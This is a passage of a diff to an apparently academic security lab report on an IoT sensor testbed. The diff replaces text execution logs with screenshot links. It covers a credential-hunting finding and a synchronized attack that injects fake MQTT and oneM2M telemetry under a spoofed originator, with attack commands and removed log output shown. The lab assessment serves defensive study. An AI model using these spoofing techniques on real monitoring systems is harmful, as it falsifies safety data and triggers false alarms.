-  - `bridge.py`: Plain HTTP endpoints without mutual TLS or bearer authorization tokens.
+- **Audit Findings Terminal Capture:**
+  ![Attack D6 Credential Hunting](../evidence/lab1/screenshots/D6_credential_hunting_audit.png)
 - **Analysis (MTSFB T-Sec-6 / R-Sec-4):** Secrets stored unencrypted in repository code.
 
 ### 9.7 Attack D7: Synchronized Simultaneous Multi-Sensor Attack
@@ -1362,17 +1157,8 @@ curl -X GET "http://<TARGET_IP>:7579/Mobius/sensor01/telemetry/la" \
   ```bash
   python scripts/bot_attacks.py 6
   ```
-- **Execution Log:**
-  ```text
-  >> [ATTACK 1] INJECTING FAKE TELEMETRY TO SENSOR01 (temp=99.9 C, hum=12%)...
-  [+] MQTT Published to campus/sensor01/telemetry successfully.
-  >> [ATTACK 2] INJECTING FAKE TELEMETRY TO SENSOR02 (temp=88.8 C, hum=95%)...
-  [+] MQTT Published to campus/sensor02/telemetry successfully.
-  >> [ATTACK 3] DIRECT ONEM2M SPOOFING WITH ORIGINATOR 'Chacker'...
-  [+] Direct oneM2M HTTP POST to /Mobius/sensor01/telemetry -> Status 201, RSC: 2001
-  [+] Direct oneM2M HTTP POST to /Mobius/sensor02/telemetry -> Status 201, RSC: 2001
-  [*] ATTACK COMPLETE: Both sensors compromised and locked in alert state for 45 seconds.
-  ```
+- **Terminal Capture:**
+  ![Attack D7 Synchronized Multi-Sensor Attack](../evidence/lab1/screenshots/D7_synchronized_multi_sensor_attack.png)
 - **System Impact:** Live dashboard (`LIVE_DASHBOARD.html`) immediately triggered red high-temperature alert banners across all monitoring dials.
 
 ---
